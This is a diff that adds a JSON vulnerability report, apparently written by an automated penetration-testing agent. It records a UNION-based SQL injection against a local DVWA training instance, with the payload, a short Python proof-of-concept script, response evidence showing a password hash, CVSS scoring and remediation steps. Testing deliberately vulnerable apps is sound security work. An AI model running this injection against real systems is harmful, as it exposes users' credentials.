@@ -1,0 +1,37 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection on DVWA /vulnerabilities/sqli/ parameter id",
+    "severity": "high",
+    "timestamp": "2026-12-10 03:30:09 UTC",
+    "description": "The `id` parameter in the SQL Injection page is vulnerable to UNION-based injection, allowing enumeration of the users table.",
+    "impact": "Retrieves usernames and password hashes from the `users` table, exposing all credentials.",
+    "target": "http://host.docker.internal:4280",
+    "technical_analysis": "The page constructs a SQL query using the `id` GET parameter without sanitization. By injecting `1' UNION SELECT user, password FROM users-- ` the query is altered to return rows from the `users` table, which are displayed in the response.",
+    "poc_description": "1. Log in as `admin`/`password`.\n2. Set DVWA security level to low.\n3. Send GET request to `/vulnerabilities/sqli/?id=1' UNION SELECT user, password FROM users-- &Submit=Submit`.\n4. Observe usernames and password hashes in the response.",
+    "poc_script_code": "import requests\nbase='http://host.docker.internal:4280'\ns=requests.Session()\n# login and set low security omitted for brevity\npayload=\"1' UNION SELECT user, password FROM users-- \"\nresp=s.get(f'{base}/vulnerabilities/sqli/', params={'id':payload,'Submit':'Submit'}, verify=False)\nprint(resp.text)",
+    "remediation_steps": "Use prepared statements or parameterized queries for all database access. Escape or whitelist user input before embedding it in SQL. Set DVWA security level to high/impossible in production.",
+    "evidence": "HTTP/1.1 200 OK\nServer: nginx/1.30.6\nContent-Type: text/html;charset=utf-8\n...\n<pre>ID: 1' UNION SELECT user, password FROM users-- <br />First name: admin<br />Surname: admin</pre>\n<pre>ID: 1' UNION SELECT user, password FROM users-- <br />First name: admin<br />Surname: 5f4dcc3b5aa765d61d8327deb882cf99</pre>\n...",
+    "assumptions": "The attacker can set the security level to low (or target is deployed with low security). The login credentials are known.",
+    "counterevidence": "No input validation, CSRF token, or prepared statements are present. The page displays raw query results directly, confirming lack of sanitization.",
+    "confidence": "high",
+    "severity_change_conditions": "If the application were configured with a higher security level (parameterized queries), the vulnerability would be mitigated.",
+    "fix_effort": "low",
+    "cvss": 7.5,
+    "cvss_breakdown": {
+      "attack_vector": "N",
+      "attack_complexity": "L",
+      "privileges_required": "N",
+      "user_interaction": "N",
+      "scope": "U",
+      "confidentiality": "H",
+      "integrity": "N",
+      "availability": "N"
+    },
+    "endpoint": "/vulnerabilities/sqli/",
+    "method": "GET",
+    "finding_class": "dynamic",
+    "agent_id": "a25ee951",
+    "agent_name": "Root Agent"
+  }
+]
